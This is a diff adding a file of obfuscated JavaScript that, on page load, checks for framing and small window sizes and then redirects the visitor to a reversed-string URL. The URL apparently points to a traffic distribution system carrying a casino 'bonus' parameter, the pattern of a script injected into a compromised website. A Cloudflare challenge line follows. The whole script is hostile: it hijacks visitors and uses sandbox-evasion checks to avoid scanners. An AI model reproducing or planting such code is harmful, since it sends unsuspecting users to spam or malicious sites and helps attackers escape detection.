@@ -1,0 +1,61 @@
+<!--
+
+var txiwy = 0;
+if( top.frames.length ) txiwy = 1;
+
+
+var elvmn = 0;
+datawindow=Size();
+if( datawindow[0] < 301 || datawindow[1] < 201 ) elvmn=1;
+if( Width() < 301 || Height() < 201 ) elvmn=1;
+
+
+window.location = deurl("3?igc.mowp/sdt/ag.zratstib//:ptth")+"&txiwy="+txiwy+"&elvmn="+elvmn+"&uaxvl=3749790840&ur=1&HTTP_REFERER=&bonus=bitstarz&ask=";
+
+function deurl(s)
+{
+	return s.split("").reverse().join("");
+}
+
+function Size() {
+  var myWidth = 0, myHeight = 0;
+  if( typeof( window.innerWidth ) == 'number' ) {
+    //Non-IE
+    myWidth = window.innerWidth;
+    myHeight = window.innerHeight;
+  } else if( document.documentElement && ( document.documentElement.clientWidth || document.documentElement.clientHeight ) ) {
+    //IE 6+ in 'standards compliant mode'
+    myWidth = document.documentElement.clientWidth;
+    myHeight = document.documentElement.clientHeight;
+  } else if( document.body && ( document.body.clientWidth || document.body.clientHeight ) ) {
+    //IE 4 compatible
+    myWidth = document.body.clientWidth;
+    myHeight = document.body.clientHeight;
+  }
+
+	return [ myWidth, myHeight ];
+}
+
+function Width() {
+	return Results (
+		window.innerWidth ? window.innerWidth : 0,
+		document.documentElement ? document.documentElement.clientWidth : 0,
+		document.body ? document.body.clientWidth : 0
+	);
+}
+function Height() {
+	return Results (
+		window.innerHeight ? window.innerHeight : 0,
+		document.documentElement ? document.documentElement.clientHeight : 0,
+		document.body ? document.body.clientHeight : 0
+	);
+}
+function Results(n_win, n_docel, n_body) {
+	var n_result = n_win ? n_win : 0;
+	if (n_docel && (!n_result || (n_result > n_docel)))
+		n_result = n_docel;
+	return n_body && (!n_result || (n_result > n_body)) ? n_body : n_result;
+}
+
+//-->
+(function(){window['__CF$cv$params']={r:'6a31b68b5af3c7e2',m:'RrZ.veH_RpWOrjpQqDOturboNB4XATEftAFDOga0Rz0-1635062862-0-AbfWMx/L4TNRwf9mBCnd9MopugWf2tGo6+RbsXKs4yEDpiYFNXj8dAg1kotifXngEzJfxqm6+I3+XwfoH5SLTYN6j6mztWb9/AUcZ95fDsGnZIcenysWMTfblgD5w4QJhcDfZKt9XwZ0Jgcs6rpWGiJHuInTPltEZsH6sLmlXkcNrjoBz7nJhzhg1in1DAsGUg==',s:[0xc6f328f537,0xa70fc662f7],u:'/cdn-cgi/challenge-platform/h/b'}})();
